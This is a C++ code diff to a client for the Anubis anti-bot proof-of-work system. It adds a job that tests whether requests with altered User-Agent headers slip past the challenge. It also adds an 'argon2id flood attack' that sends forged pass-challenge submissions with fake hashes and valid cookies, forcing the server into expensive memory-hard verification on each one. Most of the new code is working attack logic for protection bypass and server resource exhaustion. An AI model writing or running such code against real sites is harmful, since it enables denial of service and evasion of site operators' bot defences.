@@ -8,6 +8,7 @@
 #include <iostream>
 #include <optional>
 #include <memory>
+#include <atomic>
 
 #include <curl/curl.h>
 
@@ -57,7 +58,15 @@ namespace anubis
         simdjson::ondemand::object o;
         SIMDJSON_TRY(val.get_object().get(o));
         SIMDJSON_TRY(o["algorithm"].get(out.algorithm));
-        SIMDJSON_TRY(o["difficulty"].get(out.difficulty));
+        // argon2id challenges omit "difficulty" here; treat it as optional (we only need it to solve
+        // the fast/slow/sha256 schemes, which always include it).
+        {
+            simdjson::ondemand::value d;
+            auto derr = o["difficulty"].get(d);
+            if (derr == simdjson::SUCCESS) { SIMDJSON_TRY(d.get(out.difficulty)); }
+            else if (derr == simdjson::NO_SUCH_FIELD) { out.difficulty = 0; }
+            else { return derr; }
+        }
         return simdjson::SUCCESS;
     }
     simdjson::error_code tag_invoke(simdjson::deserialize_tag, auto &val, Metadata &out) noexcept
@@ -79,7 +88,14 @@ namespace anubis
         SIMDJSON_TRY(o["method"].get(out.method));
         SIMDJSON_TRY(o["randomData"].get(out.randomData));
         SIMDJSON_TRY(o["policyRuleHash"].get(out.policyRuleHash));
-        SIMDJSON_TRY(o["difficulty"].get(out.difficulty));
+        // argon2id challenges omit "difficulty" here too; optional for the same reason as in Rules.
+        {
+            simdjson::ondemand::value d;
+            auto derr = o["difficulty"].get(d);
+            if (derr == simdjson::SUCCESS) { SIMDJSON_TRY(d.get(out.difficulty)); }
+            else if (derr == simdjson::NO_SUCH_FIELD) { out.difficulty = 0; }
+            else { return derr; }
+        }
         SIMDJSON_TRY(o["spent"].get(out.spent));
         simdjson::ondemand::value ext;
         SIMDJSON_TRY(o["extensions"].get(ext));
@@ -335,7 +351,7 @@ namespace anubis
     {
         session = std::make_shared<cpr::Session>();
         session->SetHeader(cpr::Header{
-            {"User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36"},
+            {"User-Agent", kBrowserUserAgent},
             {"Accept", "text/html,*/*"},
             {"Accept-Encoding", "gzip"}});
         // Lets curl decode the gzip bodies the header above asks for (on every request, not just the first)
@@ -517,5 +533,207 @@ namespace anubis
     std::unique_ptr<batch::Job> makeJob(const std::string &protected_url)
     {
         return std::make_unique<AnubisSolver>(protected_url);
+    }
+
+    namespace
+    {
+        // True if the body looks like an Anubis challenge interstitial rather than the protected
+        // content. We key off the markers the solver itself parses (the challenge <script> blocks)
+        // and the Anubis API path, which are stable across the JS/WASM challenge methods. We do NOT
+        // assume the bypass happened: every response is inspected.
+        bool looksLikeAnubisChallenge(const std::string &body)
+        {
+            return body.find("anubis_challenge") != std::string::npos ||
+                   body.find("anubis_base_prefix") != std::string::npos ||
+                   body.find("within.website/x/cmd/anubis") != std::string::npos;
+        }
+
+        // A batch::Job that GETs the protected URL once with a chosen User-Agent and classifies the
+        // response as let-through / challenged / error. No proof-of-work is ever solved.
+        class UaBypassJob : public batch::Job
+        {
+            std::string url;
+            std::shared_ptr<std::atomic<uint64_t>> challenged;
+            int step = 0; // 0 = GET, 1 = done
+
+        public:
+            UaBypassJob(std::string url, const std::string &user_agent,
+                        std::shared_ptr<std::atomic<uint64_t>> challenged)
+                : url(std::move(url)), challenged(std::move(challenged))
+            {
+                session = std::make_shared<cpr::Session>();
+                // Deliberately omit the browser User-Agent. An empty string makes libcurl send no
+                // User-Agent header at all; a supplied value is sent verbatim.
+                session->SetHeader(cpr::Header{
+                    {"Accept", "text/html,*/*"},
+                    {"Accept-Encoding", "gzip"}});
+                session->SetUserAgent(cpr::UserAgent{user_agent});
+                session->SetAcceptEncoding(cpr::AcceptEncoding{});
+            }
+
+            batch::Stage stage() const override { return step == 0 ? batch::Stage::Request : batch::Stage::Done; }
+
+            cpr::MultiPerform::HttpMethod prepareRequest() override
+            {
+                session->SetUrl(cpr::Url{url});
+                return cpr::MultiPerform::HttpMethod::GET_REQUEST;
+            }
+
+            void handleResponse(cpr::Response &resp) override
+            {
+                step = 1; // one shot, always done after the GET
+                if (resp.error)
+                {
+                    error = std::format("GET {} failed: {}", url, resp.error.message);
+                    success = false;
+                    return;
+                }
+                if (resp.status_code >= 400)
+                {
+                    error = std::format("HTTP {}", resp.status_code);
+                    success = false;
+                    return;
+                }
+                if (looksLikeAnubisChallenge(resp.text))
+                {
+                    challenged->fetch_add(1, std::memory_order_relaxed);
+                    error = "challenged (Anubis served a challenge)";
+                    success = false;
+                    return;
+                }
+                // No challenge markers and a non-error status: the request was let straight through.
+                success = true;
+            }
+
+            void solve(bool) override {} // never reached: no Solve stage
+
+            // These requests go straight at the protected resource (no challenge involved).
+            batch::Traffic trafficClass() const override { return batch::Traffic::Protected; }
+        };
+    }
+
+    std::unique_ptr<batch::Job> makeUaBypassJob(const std::string &protected_url,
+                                                const std::string &user_agent,
+                                                std::shared_ptr<std::atomic<uint64_t>> challenged)
+    {
+        return std::make_unique<UaBypassJob>(protected_url, user_agent, std::move(challenged));
+    }
+
+    // --- argon2id flood attack -----------------------------------------------------------------
+
+    const char *algorithmName(Algorithm algorithm)
+    {
+        switch (algorithm)
+        {
+        case Algorithm::fast: return "fast";
+        case Algorithm::slow: return "slow";
+        case Algorithm::sha256: return "sha256";
+        case Algorithm::argon2id: return "argon2id";
+        case Algorithm::hashx: return "hashx";
+        case Algorithm::metarefresh: return "metarefresh";
+        case Algorithm::preact: return "preact";
+        case Algorithm::unset:
+        default: return "none";
+        }
+    }
+
+    Algorithm AnubisSolver::probeChallenge()
+    {
+        session->SetUrl(cpr::Url{protected_url});
+        cpr::Response response = session->Get();
+        if (response.error)
+            throw HTTPException(std::format("GET {} failed: {}", protected_url, response.error.message));
+        probe_cookies = response.cookies;
+
+        auto htmldoc = HTMLDocument(response);
+        // Absence of the challenge <script> means we were let straight through (redirected to the
+        // real page), not challenged. Don't throw: the caller decides what to do about that.
+        if (htmldoc.getElementById("anubis_challenge", htmldoc.root()) == nullptr)
+            return Algorithm::unset;
+
+        auto scriptText = [&](const char *id) -> lxb_dom_node_t *
+        {
+            lxb_dom_node_t *el = htmldoc.getElementById(id, htmldoc.root());
+            if (el == nullptr || el->first_child == nullptr)
+                throw ParseException("Anubis challenge page is missing expected <script> elements");
+            return el->first_child;
+        };
+        base_prefix = getStringFromTextNode(scriptText("anubis_base_prefix"));
+        public_url = getStringFromTextNode(scriptText("anubis_public_url"));
+        parseChallengeSpecFromTextNode(scriptText("anubis_challenge"));
+        // Precompute the redirect target. For a forged submission the redirect is cosmetic (we never
+        // pass), so fall back to the protected URL if it cannot be derived rather than failing.
+        try {
+            redir_cached = chooseRedirect(protected_url, public_url);
+        } catch (const std::exception&) {
+            redir_cached = protected_url;
+        }
+        return challenge_specification.rules.algorithm;
+    }
+
+    cpr::Cookies AnubisSolver::challengeCookies() const
+    {
+        return probe_cookies;
+    }
+
+    std::string AnubisSolver::buildFakePassURL(uint64_t nonce)
+    {
+        // A wrong, correctly-shaped response hash (64 hex chars, like the WASM/sha256 digest). The
+        // server still has to recompute the hash for this nonce to reject it — which for argon2id is
+        // the expensive, memory-hard operation this attack forces it to do per forged submission.
+        static const std::string fake_response(64, '0');
+        return makePassURL(base_prefix, challenge_specification.challenge.id, fake_response,
+                           std::to_string(nonce), redir_cached, "1000");
+    }
+
+    namespace
+    {
+        // GETs one (forged) pass-challenge URL, carrying the verification cookie so the server treats
+        // it as a genuine submission and does the verification work. The response is never inspected:
+        // every forged nonce that reaches the server counts as sent.
+        class ArgonFloodJob : public batch::Job
+        {
+            std::string url;
+            int step = 0;
+
+        public:
+            ArgonFloodJob(std::string url, const cpr::Cookies &cookies) : url(std::move(url))
+            {
+                session = std::make_shared<cpr::Session>();
+                session->SetHeader(cpr::Header{
+                    {"User-Agent", kBrowserUserAgent},
+                    {"Accept", "text/html,*/*"},
+                    {"Accept-Encoding", "gzip"}});
+                session->SetAcceptEncoding(cpr::AcceptEncoding{});
+                session->SetCookies(cookies);
+            }
+
+            batch::Stage stage() const override { return step == 0 ? batch::Stage::Request : batch::Stage::Done; }
+
+            cpr::MultiPerform::HttpMethod prepareRequest() override
+            {
+                session->SetUrl(cpr::Url{url});
+                return cpr::MultiPerform::HttpMethod::GET_REQUEST;
+            }
+
+            void handleResponse(cpr::Response &resp) override
+            {
+                step = 1;
+                if (resp.error)
+                {
+                    error = std::format("pass-challenge request failed: {}", resp.error.message);
+                    success = false;
+                    return;
+                }
+                success = true; // any response = the forged solution was delivered and processed
+            }
+
+            void solve(bool) override {} // never reached: no Solve stage
+        };
+    }
+
+    std::unique_ptr<batch::Job> makeArgonFloodJob(const std::string &pass_url, const cpr::Cookies &cookies)
+    {
+        return std::make_unique<ArgonFloodJob>(pass_url, cookies);
     }
 }
